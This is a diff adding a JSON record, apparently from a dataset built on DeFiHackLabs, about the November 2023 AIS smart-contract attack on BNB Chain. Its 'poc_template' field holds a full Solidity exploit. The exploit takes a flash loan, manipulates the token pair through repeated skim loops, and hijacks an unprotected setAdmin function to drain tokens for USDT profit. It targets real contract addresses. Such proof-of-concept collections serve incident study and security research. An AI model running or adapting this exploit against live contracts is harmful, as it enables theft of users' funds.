@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20231101_ais",
+  "slug": "ais_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AIS",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "AIS - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~$61k\n// Frontrunner: https://bscscan.com/address/0x7cb74265e3e2d2b707122bf45aea66137c6c8891\n// Original Attacker: https://bscscan.com/address/0x84f37F6cC75cCde5fE9bA99093824A11CfDc329D\n// Frontrunner Contract: https://bscscan.com/address/0x15ffd1d02b3918c9e56f75e30d23786d3ef2b5bc\n// Original Attack Contract: https://bscscan.com/address/0xf6f60b0e83d9837c1f247c575c8583b1d085d351\n// Vulnerable Contract:\n// https://bscscan.com/address/0x6844ef18012a383c14e9a76a93602616ee9d6132\n// https://bscscan.com/address/0xffac2ed69d61cf4a92347dcd394d36e32443d9d7\n// Attack Tx: https://bscscan.com/tx/0x0be817b6a522a111e06293435c233dab6576d7437d0e148b45efcf7ab8a10de0\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1729861048004391306\n\ninterface IAIS is IERC20 {\n    function setSwapPairs(\n        address _address\n    ) external;\n    function harvestMarket() external;\n}\n\ninterface VulContract {\n    function setAdmin(\n        address _admin\n    ) external;\n    function transferToken(address _from, address _to, uint256 _tokenId) external;\n}\n\ncontract AISExploit is Test {\n    IERC20 usdt = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IAIS AIS = IAIS(0x6844Ef18012A383c14E9a76a93602616EE9d6132);\n\n    Uni_Pair_V3 pool = Uni_Pair_V3(0x4f31Fa980a675570939B737Ebdde0471a4Be40Eb);\n    Uni_Pair_V2 usdt_ais = Uni_Pair_V2(0x1219F2699893BD05FE03559aA78e0923559CF0cf);\n    Uni_Router_V2 router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    VulContract vulContract = VulContract(0xFFAc2Ed69D61CF4a92347dCd394D36E32443D9d7);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 33_916_687);\n\n        vm.label(address(usdt), \"USDT\");\n        vm.label(address(AIS), \"AIS\");\n        vm.label(address(pool), \"pool\");\n        vm.label(address(usdt_ais), \"usdt_ais pair\");\n        vm.label(address(router), \"router\");\n    }\n\n    function testExploit() public {\n        uint256 balanceBefore = usdt.balanceOf(address(this));\n\n        usdt.approve(address(router), type(uint256).max);\n        AIS.approve(address(router), type(uint256).max);\n\n        pool.flash(address(this), 3_000_000 ether, 0, new bytes(1));\n        uint256 balanceAfter = usdt.balanceOf(address(this));\n        emit log_named_decimal_uint(\"USDT profit\", balanceAfter - balanceBefore, usdt.decimals());\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256, /*fee1*/ bytes memory /*data*/ ) public {\n        swap(3_000_000 ether, address(usdt), address(AIS));\n\n        usdt_ais.skim(address(this));\n        for (uint256 i = 0; i < 100; i++) {\n            uint256 balance = AIS.balanceOf(address(this));\n            AIS.transfer(address(usdt_ais), balance * 90 / 100);\n            AIS.transfer(address(usdt_ais), 0);\n            usdt_ais.skim(address(this));\n            usdt_ais.skim(address(this));\n        }\n\n        AIS.harvestMarket();\n        vulContract.setAdmin(address(this));\n\n        uint256 amount = AIS.balanceOf(address(vulContract)) * 90 / 100;\n        vulContract.transferToken(address(AIS), address(this), amount);\n        AIS.setSwapPairs(address(this));\n\n        AIS.transfer(address(usdt_ais), AIS.balanceOf(address(this)));\n        AIS.transfer(address(usdt_ais), 0);\n        swap(0, address(AIS), address(usdt));\n\n        usdt.transfer(address(pool), 3_000_000 ether + fee0);\n    }\n\n    function swap(uint256 amountIn, address tokenIn, address tokenOut) internal {\n        address[] memory path = new address[](2);\n        path[0] = tokenIn;\n        path[1] = tokenOut;\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amountIn, 0, path, address(this), block.timestamp);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/AIS_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1729861048004391306"
+    ]
+  }
+}
